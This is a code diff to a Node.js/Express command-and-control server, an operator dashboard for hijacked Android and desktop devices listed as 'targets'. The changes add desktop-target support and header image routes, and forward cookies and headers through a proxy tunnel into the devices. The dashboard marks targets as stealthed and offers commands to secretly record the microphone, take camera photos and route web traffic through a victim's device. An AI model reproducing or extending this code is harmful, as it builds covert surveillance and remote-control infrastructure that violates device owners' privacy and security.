@@ -74,12 +74,64 @@ app.get('/logout', (req, res) => {
 </html>`);
 });
 
+app.get(['/c2/render_c2_header*', '/c2/header_render*'], (req, res) => {
+    res.setHeader('Content-Type', 'image/png');
+    res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
+    res.setHeader('Pragma', 'no-cache');
+    res.setHeader('Expires', '0');
+    const renderPath = path.join(__dirname, 'c2', 'render_c2_header.png');
+    if (fs.existsSync(renderPath)) {
+        res.sendFile(renderPath);
+    } else {
+        res.sendFile(path.join(__dirname, 'c2', 'header_dashboard.png'));
+    }
+});
+
 app.get('/c2/header_dashboard*', (req, res) => {
     res.setHeader('Content-Type', 'image/png');
     res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
     res.setHeader('Pragma', 'no-cache');
     res.setHeader('Expires', '0');
     res.sendFile(path.join(__dirname, 'c2', 'header_dashboard.png'));
+});
+
+app.get(['/c2/header_mac*', '/c2/apple_header*'], (req, res) => {
+    res.setHeader('Content-Type', 'image/png');
+    res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
+    res.setHeader('Pragma', 'no-cache');
+    res.setHeader('Expires', '0');
+    const macPath = path.join(__dirname, 'c2', 'header_mac.png');
+    if (fs.existsSync(macPath)) {
+        res.sendFile(macPath);
+    } else {
+        res.sendFile(path.join(__dirname, 'c2', 'header_dashboard.png'));
+    }
+});
+
+app.get(['/c2/header_windows*', '/c2/windows_header*'], (req, res) => {
+    res.setHeader('Content-Type', 'image/png');
+    res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
+    res.setHeader('Pragma', 'no-cache');
+    res.setHeader('Expires', '0');
+    const winPath = path.join(__dirname, 'c2', 'header_windows.png');
+    if (fs.existsSync(winPath)) {
+        res.sendFile(winPath);
+    } else {
+        res.sendFile(path.join(__dirname, 'c2', 'header_dashboard.png'));
+    }
+});
+
+app.get(['/c2/header_linux*', '/c2/linux_header*'], (req, res) => {
+    res.setHeader('Content-Type', 'image/png');
+    res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
+    res.setHeader('Pragma', 'no-cache');
+    res.setHeader('Expires', '0');
+    const linPath = path.join(__dirname, 'c2', 'header_linux.png');
+    if (fs.existsSync(linPath)) {
+        res.sendFile(linPath);
+    } else {
+        res.sendFile(path.join(__dirname, 'c2', 'header_dashboard.png'));
+    }
 });
 
 app.use('/c2', express.static(path.join(__dirname, 'c2'), {
@@ -240,19 +292,24 @@ function serveLoginPage(req, res, errorMsg = '') {
     <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; }
-        body { background-color: #02080d; background-image: radial-gradient(circle at 50% 0%, rgba(0,242,255,.16) 0, rgba(0,168,179,.05) 40%, transparent 80%), radial-gradient(circle at 0% 100%, rgba(0,242,255,.09) 0, transparent 50%), radial-gradient(circle at 100% 100%, rgba(0,242,255,.09) 0, transparent 50%), url("data:image/svg+xml,%3Csvg width='400' height='400' viewBox='0 0 400 400' xmlns='http://www.w3.org/2000/svg'%3E%3Cpath d='M0 40h400M0 80h400M0 120h400M0 160h400M0 200h400M0 240h400M0 280h400M0 320h400M0 360h400 M40 0v400M80 0v400M120 0v400M160 0v400M200 0v400M240 0v400M280 0v400M320 0v400M360 0v400' stroke='%2300f2ff' stroke-width='0.3' stroke-opacity='0.03'/%3E%3Crect x='150' y='150' width='100' height='100' rx='8' fill='%23030f14' stroke='%2300f2ff' stroke-width='1.2' stroke-opacity='0.22'/%3E%3Crect x='168' y='168' width='64' height='64' rx='4' fill='%2300f2ff' fill-opacity='0.02' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.18'/%3E%3Ccircle cx='162' cy='162' r='2' fill='%2300f2ff' fill-opacity='0.35'/%3E%3Cpath d='M165 150v-12M180 150v-12M195 150v-12M210 150v-12M225 150v-12 M165 250v12M180 250v12M195 250v12M210 250v12M225 250v12 M150 165h-12M150 180h-12M150 195h-12M150 210h-12M150 225h-12 M250 165h12M250 180h12M250 195h12M250 210h12M250 225h12' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.25'/%3E%3Crect x='30' y='30' width='50' height='50' rx='5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.18'/%3E%3Cpath d='M40 30v-8M55 30v-8M70 30v-8 M40 80v8M55 80v8M70 80v8 M30 40h-8M30 55h-8M30 70h-8 M80 40h8M80 55h8M80 70h8' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.2'/%3E%3Crect x='320' y='320' width='50' height='50' rx='5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.18'/%3E%3Cpath d='M330 320v-8M345 320v-8M360 320v-8 M330 370v8M345 370v8M360 370v8 M320 330h-8M320 345h-8M320 360h-8 M370 330h8M370 345h8M370 360h8' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.2'/%3E%3Cpath d='M165 138V80L135 50H0' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M180 138V95L150 65H10' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.11' stroke-dasharray='8,4'/%3E%3Cpath d='M195 138V70L225 40H400' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M210 138V100L250 60H380' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.11'/%3E%3Cpath d='M165 262V320L125 360H0' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M195 262V310L235 350H400' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M210 262V335L260 385H390' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.11' stroke-dasharray='10,5'/%3E%3Cpath d='M138 165H80L50 135V0' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M138 195H70L30 235V400' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M262 165H320L350 135V0' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M262 195H330L370 235V400' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.14'/%3E%3Cpath d='M262 210H340L380 250V390' fill='none' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.11' stroke-dasharray='6,3'/%3E%3Crect x='125' y='46' width='12' height='8' rx='2' fill='%2300f2ff' fill-opacity='0.05' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.22'/%3E%3Crect x='235' y='36' width='12' height='8' rx='2' fill='%2300f2ff' fill-opacity='0.05' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.22'/%3E%3Crect x='340' y='125' width='8' height='12' rx='2' fill='%2300f2ff' fill-opacity='0.05' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.22'/%3E%3Crect x='44' y='225' width='8' height='12' rx='2' fill='%2300f2ff' fill-opacity='0.05' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.22'/%3E%3Crect x='115' y='354' width='12' height='8' rx='2' fill='%2300f2ff' fill-opacity='0.05' stroke='%2300f2ff' stroke-width='0.8' stroke-opacity='0.22'/%3E%3Ccircle cx='135' cy='50' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='135' cy='50' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3Ccircle cx='225' cy='40' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='225' cy='40' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3Ccircle cx='350' cy='135' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='350' cy='135' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3Ccircle cx='50' cy='135' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='50' cy='135' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3Ccircle cx='125' cy='360' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='125' cy='360' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3Ccircle cx='235' cy='350' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='235' cy='350' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3Ccircle cx='370' cy='235' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='370' cy='235' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3Ccircle cx='30' cy='235' r='3.5' fill='%23030f14' stroke='%2300f2ff' stroke-width='1' stroke-opacity='0.35'/%3E%3Ccircle cx='30' cy='235' r='1.5' fill='%2300f2ff' fill-opacity='0.5'/%3E%3C/svg%3E"); background-size: 100% 100%, 100% 100%, 100% 100%, 400px 400px; background-position: center, center, center, 0 0; color: #00f2ff; font-family: 'Orbitron', sans-serif; display: flex; align-items: center; justify-content: center; min-height: 100vh; width: 100%; overflow: hidden; padding: 15px; }
-        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%; max-width: 450px; position: relative; }
-        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: 1.6rem; letter-spacing: 3px; margin-bottom: 20px; color: #00f2ff; line-height: 1.2; text-transform: uppercase; }
+        body { background-color: #02080d; background-image: radial-gradient(circle at 50% 0%, rgba(0,242,255,.16) 0, rgba(0,168,179,.05) 40%, transparent 80%), radial-gradient(circle at 0% 100%, rgba(0,242,255,.09) 0, transparent 50%), radial-gradient(circle at 100% 100%, rgba(0,242,255,.09) 0, transparent 50%); color: #00f2ff; font-family: 'Orbitron', sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; width: 100%; overflow-x: hidden; padding: 15px; }
+        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%; max-width: 450px; position: relative; overflow: hidden; word-break: break-word; overflow-wrap: break-word; }
+        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: clamp(1.1rem, 5vw, 1.6rem) !important; letter-spacing: 2px !important; margin-bottom: 20px; color: #00f2ff; line-height: 1.2; text-transform: uppercase; word-break: break-word; overflow-wrap: break-word; }
         input[type=password] { background: #000; border: 1px solid rgba(0,242,255,0.4); color: #fff; padding: 14px; margin-bottom: 20px; width: 100%; border-radius: 8px; outline: none; text-align: center; font-family: 'Orbitron', monospace; font-size: 16px; transition: 0.3s; }
         input[type=password]:focus { border-color: #00f2ff; box-shadow: 0 0 20px rgba(0,242,255,0.3); }
         button { background: rgba(0,242,255,0.1); border: 1px solid #00f2ff; color: #00f2ff; padding: 14px 28px; width: 100%; border-radius: 8px; font-weight: 900; font-family: 'Orbitron', sans-serif; cursor: pointer; letter-spacing: 2px; text-transform: uppercase; transition: 0.3s; }
         button:hover { background: #00f2ff; color: #000; box-shadow: 0 0 30px #00f2ff; }
-        .error-msg { color: #ff3131; font-size: 0.75rem; margin-bottom: 15px; font-weight: bold; letter-spacing: 1px; }
+        .error-msg { color: #ff3131; font-size: 0.75rem; margin-bottom: 15px; font-weight: bold; letter-spacing: 1px; word-break: break-word; }
+        @media (max-width: 480px) {
+            .login-card { padding: 22px 16px !important; max-width: 95vw !important; }
+            .title-font { font-size: 1.15rem !important; letter-spacing: 1px !important; margin-bottom: 14px !important; }
+            input[type=password], button { padding: 12px !important; font-size: 14px !important; }
+        }
     </style>
 </head>
 <body>
     <div class="login-card">
-        <img src="/c2/header_dashboard_v160.png?v=${Date.now()}" style="width: 100%; max-width: 360px; height: auto; margin: 0 auto 20px auto; display: block; object-fit: contain;" alt="LAB-RATS">
+        <img src="/c2/render_c2_header.png?v=${Date.now()}" style="width: 100%; max-width: 360px; height: auto; margin: 0 auto 20px auto; display: block; object-fit: contain;" alt="LAB-RATS">
         <div class="title-font">C2 OPERATOR AUTH</div>
         ${errorMsg ? `<div class="error-msg">${errorMsg}</div>` : ''}
         <form action="/login" method="POST">
@@ -260,8 +317,8 @@ function serveLoginPage(req, res, errorMsg = '') {
             <button type="submit">AUTHENTICATE</button>
         </form>
     </div>
-    <div class="card" style="text-align: center; color: var(--neon-cyan); font-size: 0.7rem; margin-top: 30px; font-family: 'Orbitron', sans-serif; letter-spacing: 1px; line-height: 1.5; padding: 18px 20px; max-width: 450px; width: 100%;">
-        &copy;K4N3CO.LABS 2026 &nbsp;//&nbsp; "The one's who MIND don't matter... The one's who MATTER don't mind..." &nbsp;//&nbsp; Push the Limits
+    <div class="card" style="text-align: center; color: var(--neon-cyan); font-size: 0.65rem; margin-top: 20px; font-family: 'Orbitron', sans-serif; letter-spacing: 0.5px; line-height: 1.5; padding: 10px; max-width: 450px; width: 100%; word-break: break-word; overflow-wrap: break-word;">
+        &copy;K4N3CO.LABS 2026 // "The ones who MIND don't matter... The ones who MATTER don't mind..." // Push the Limits
     </div>
 </body>
 </html>`;
@@ -290,20 +347,20 @@ function handleCheckin(req, res) {
         const deviceId = data.deviceId || data.model || data.device || brand || 'Android Target';
 
         const existing = devices.get(deviceId);
-        const alias = (existing && existing.alias) ? existing.alias : (data.alias || '');
+        const alias = (data.alias && data.alias.trim()) ? data.alias.trim() : ((existing && existing.alias) ? existing.alias : '');
 
         const entry = {
+            ...data,
             deviceId,
             brand,
             model,
             alias,
-            os: data.os || 'Android 16',
-            battery: data.battery || '100%',
-            ip: data.ip || req.ip || '127.0.0.1',
-            port: data.port || 9191,
+            os: data.os || (existing ? existing.os : 'Android 16'),
+            battery: data.battery || (existing ? existing.battery : '100%'),
+            ip: data.ip || req.ip || (existing ? existing.ip : '127.0.0.1'),
+            port: data.port || (existing ? existing.port : 9191),
             stealth: (data.stealth !== undefined && data.stealth !== null) ? (data.stealth === true || data.stealth === 'true' || data.stealth === 1 || data.stealth === '1') : (existing && existing.stealth !== undefined ? existing.stealth : true),
-            lastSeen: new Date().toISOString(),
-            ...data
+            lastSeen: new Date().toISOString()
         };
 
         devices.set(deviceId, entry);
@@ -478,6 +535,15 @@ function handleTunnelResponse(req, res) {
         pending.res.status(data.status || 200);
         if (data.contentType) pending.res.setHeader('Content-Type', data.contentType);
         if (data.setCookie) pending.res.setHeader('Set-Cookie', data.setCookie);
+        if (data.headers) {
+            for (const [hk, hv] of Object.entries(data.headers)) {
+                if (hk.toLowerCase() === 'set-cookie') {
+                    pending.res.setHeader('Set-Cookie', hv);
+                } else if (hk.toLowerCase() !== 'content-type') {
+                    pending.res.setHeader(hk, hv);
+                }
+            }
+        }
         pending.res.send(buf);
     }
     res.json({ success: true });
@@ -616,24 +682,10 @@ app.get('/', (req, res) => {
                 ? `<span style="white-space: nowrap !important; font-family: monospace;">[${rawIp}]:${port}</span>`
                 : `<span style="white-space: nowrap !important; font-family: monospace;">${rawIp}:${port}</span>`;
 
-            return `
-            <tr>
-                <td style="font-family: monospace; color: var(--neon-cyan); white-space: nowrap !important; vertical-align: middle;">
-                    <div style="display: inline-flex; align-items: center; gap: 5px; vertical-align: middle;">
-                        <span onclick="renameDevice('${d.deviceId}', '${(d.alias || '').replace(/'/g, "\\'")}')" style="cursor:pointer; font-size:0.6rem; opacity:0.75; transition:opacity 0.2s; line-height:1; user-select:none;" onmouseover="this.style.opacity=1" onmouseout="this.style.opacity=0.75" title="Rename Target">✏️</span>
-                        <span>${displayName}</span><span style="color:#666; font-size:0.68rem;">${subName}</span>
-                    </div>
-                </td>
-                <td style="vertical-align: middle; white-space: nowrap !important;">${d.model || 'SM-F731W'}</td>
-                <td style="vertical-align: middle; white-space: nowrap !important;">Android ${d.os || '16'}</td>
-                <td style="vertical-align: middle; white-space: nowrap !important;">${d.battery || '100%'}</td>
-                <td style="font-family: monospace; color: var(--neon-green); vertical-align: middle; white-space: nowrap !important;">${formattedEndpoint}</td>
-                <td style="vertical-align: middle;">${statusBadge}</td>
-                <td style="vertical-align: middle;">${d.stealth ? '<span style="color:var(--neon-orange)">STEALTH</span>' : '<span style="color:var(--neon-green)">NORMAL</span>'}</td>
-                <td class="c2-last-seen" data-ts="${d.lastSeen || ''}" style="font-size: 0.72rem; color: #aaa; vertical-align: middle;">${formatTime(d.lastSeen)}</td>
-                <td style="vertical-align: middle; white-space: nowrap;">
-                    <div style="display: inline-flex; align-items: center; gap: 8px;">
-                        <a href="/proxy/?deviceId=${encodeURIComponent(d.deviceId)}" style="background: var(--neon-cyan); color: #000; padding: 5px 10px; border-radius: 6px; text-decoration: none; font-weight: bold; font-size: 0.65rem; display: inline-block;">CONNECT</a>
+            const isDesktopTarget = (d.brand && (d.brand.toLowerCase().includes('win') || d.brand.toLowerCase().includes('darwin') || d.brand.toLowerCase().includes('mac') || d.brand.toLowerCase().includes('linux'))) ||
+                                   (d.deviceId && (d.deviceId.toLowerCase().startsWith('win') || d.deviceId.toLowerCase().startsWith('dar') || d.deviceId.toLowerCase().startsWith('lin')));
+
+            const actionsDropdownHtml = isDesktopTarget ? '' : `
                         <select onchange="dispatchQuickCommand('${d.deviceId}', this.value); this.selectedIndex=0;" style="background: rgba(0,242,255,0.08) !important; color: var(--neon-cyan) !important; border: 1px solid var(--neon-cyan) !important; font-size: 0.65rem !important; padding: 4px 6px !important; border-radius: 6px !important; cursor: pointer; outline: none; width: auto !important; height: auto !important;">
                             <option value="" disabled selected>⚡ ACTIONS</option>
                             <option value="mic">🎙️ Record Mic (60s)</option>
@@ -643,7 +695,27 @@ app.get('/', (req, res) => {
                             <option value="volume">🔊 Max Vol + Vibrate</option>
                             <option value="photo">📷 Quick Photo (Rear)</option>
                         </select>
-                        ${dropdownGreenLight}
+                        ${dropdownGreenLight}`;
+
+            return `
+            <tr>
+                <td style="font-family: monospace; color: var(--neon-cyan); white-space: nowrap !important; vertical-align: middle;">
+                    <div style="display: inline-flex; align-items: center; gap: 5px; vertical-align: middle;">
+                        <span onclick="renameDevice('${d.deviceId}', '${(d.alias || '').replace(/'/g, "\\'")}')" style="cursor:pointer; font-size:0.6rem; opacity:0.75; transition:opacity 0.2s; line-height:1; user-select:none;" onmouseover="this.style.opacity=1" onmouseout="this.style.opacity=0.75" title="Rename Target">✏️</span>
+                        <span>${displayName}</span><span style="color:#666; font-size:0.68rem;">${subName}</span>
+                    </div>
+                </td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${d.model || 'SM-F731W'}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${isDesktopTarget ? (d.os || 'Desktop') : 'Android ' + (d.os || '16')}</td>
+                <td style="vertical-align: middle; white-space: nowrap !important;">${d.battery || '100%'}</td>
+                <td style="font-family: monospace; color: var(--neon-green); vertical-align: middle; white-space: nowrap !important;">${formattedEndpoint}</td>
+                <td style="vertical-align: middle;">${statusBadge}</td>
+                <td style="vertical-align: middle;">${d.stealth ? '<span style="color:var(--neon-orange)">STEALTH</span>' : '<span style="color:var(--neon-green)">NORMAL</span>'}</td>
+                <td class="c2-last-seen" data-ts="${d.lastSeen || ''}" style="font-size: 0.72rem; color: #aaa; vertical-align: middle;">${formatTime(d.lastSeen)}</td>
+                <td style="vertical-align: middle; white-space: nowrap;">
+                    <div style="display: inline-flex; align-items: center; gap: 8px;">
+                        <a href="/proxy/?deviceId=${encodeURIComponent(d.deviceId)}" style="background: var(--neon-cyan); color: #000; padding: 5px 10px; border-radius: 6px; text-decoration: none; font-weight: bold; font-size: 0.65rem; display: inline-block;">CONNECT</a>
+                        ${actionsDropdownHtml}
                     </div>
                 </td>
             </tr>
@@ -685,15 +757,14 @@ app.get('/', (req, res) => {
     <link rel="stylesheet" href="/c2/style.css?v=${Date.now()}">
     <style>
         .c2-header-img {
-            width: 59.8% !important;
-            max-width: 656px !important;
+            width: 75% !important;
+            max-width: 810px !important;
             height: auto !important;
             margin-top: 0px !important;
-            margin-bottom: 20px !important;
+            margin-bottom: 8px !important;
             margin-left: auto !important;
             margin-right: auto !important;
             display: block !important;
-            transform: scale(1.10, 1.03) !important;
             object-fit: contain !important;
             position: relative !important;
             top: 0 !important;
@@ -716,13 +787,13 @@ app.get('/', (req, res) => {
 </head>
 <body>
     <div class="container" style="padding-top: 2cm !important;">
-        <div class="header" style="text-align:center; padding-top: 0px !important; margin-bottom: 0;">
-            <img src="/c2/header_dashboard_v160.png?v=${Date.now()}" class="c2-header-img" alt="LAB-RATS Header">
-            <div style="font-size: 0.6rem; color: var(--neon-cyan); letter-spacing: 3px; text-transform: uppercase; margin-top: 0px; margin-bottom: 8px; text-align: center;">SYSTEM STATUS: <span style="color:#39ff14;">ONLINE</span> &nbsp;//&nbsp; ACTIVE TARGETS: <span style="color:#00f2ff; font-weight:bold;">${onlineCount} / ${deviceList.length}</span> &nbsp;//&nbsp; TIMEZONE: <span id="c2-tz-display" style="color:#ffff00;">${getLocalTimezoneDisplay()}</span></div>
+        <div class="header" style="text-align:center; padding-top: 0px !important; margin-bottom: 12px !important;">
+            <img src="/c2/render_c2_header.png?v=${Date.now()}" class="c2-header-img" alt="LAB-RATS Header">
+            <div style="font-size: 0.6rem; color: var(--neon-cyan); letter-spacing: 3px; text-transform: uppercase; margin-top: 4px; margin-bottom: 12px; text-align: center; font-family: 'Orbitron', sans-serif;">SYSTEM STATUS: <span style="color:#39ff14;">ONLINE</span> &nbsp;//&nbsp; ACTIVE TARGETS: <span style="color:#00f2ff; font-weight:bold;">${onlineCount} / ${deviceList.length}</span> &nbsp;//&nbsp; TIMEZONE: <span id="c2-tz-display" style="color:#ffff00;">${getLocalTimezoneDisplay()}</span></div>
             <script>try { const tz = Intl.DateTimeFormat().resolvedOptions().timeZone; if (tz) { const el = document.getElementById('c2-tz-display'); if (el) el.textContent = tz; } } catch(e) {}</script>
         </div>
 
-        <div class="card" style="margin-top: 0px !important; border-left: 3px solid var(--neon-cyan); padding-bottom: 20px !important; margin-bottom: 25px !important;">
+        <div class="card" style="margin-top: 10px !important; border-left: 3px solid var(--neon-cyan); padding-bottom: 20px !important; margin-bottom: 25px !important;">
             <h2 style="text-align: center; color: var(--neon-cyan); margin-bottom: 20px;">CONNECTED_TARGETS</h2>
             <div style="width: 100%; overflow-x: auto; margin-bottom: 15px;">
                 <table>
@@ -895,9 +966,14 @@ app.get('/', (req, res) => {
 app.all('*', (req, res) => {
     if (req.path === '/favicon.ico') return res.status(404).end();
 
-    let deviceId = req.query.deviceId || getCookie(req.headers.cookie, 'c2_target_device') || lastActiveDeviceId;
+    let deviceId = req.query.deviceId;
+    if (!deviceId && req.headers.cookie) {
+        deviceId = getCookie(req.headers.cookie, 'c2_target_device');
+    }
+    if (!deviceId) {
+        deviceId = lastActiveDeviceId;
+    }
 
-    // Fallback: Pick the most recently active checked-in device
     if (!deviceId && devices.size > 0) {
         let latestDevice = null;
         let latestTime = 0;
@@ -909,9 +985,7 @@ app.all('*', (req, res) => {
             }
         }
         deviceId = latestDevice || Array.from(devices.keys())[0];
-    }
-
-    if (!deviceId) deviceId = 'samsung';
+	}
 
     if (deviceId) {
         lastActiveDeviceId = deviceId;
@@ -949,6 +1023,10 @@ app.all('*', (req, res) => {
         method: req.method,
         path: relayPath,
         cookie: req.headers.cookie || '',
+        headers: {
+            'Cookie': req.headers.cookie || '',
+            'Content-Type': contentType || 'application/x-www-form-urlencoded'
+        },
         body: requestBody,
         contentType: contentType || 'application/x-www-form-urlencoded'
     };
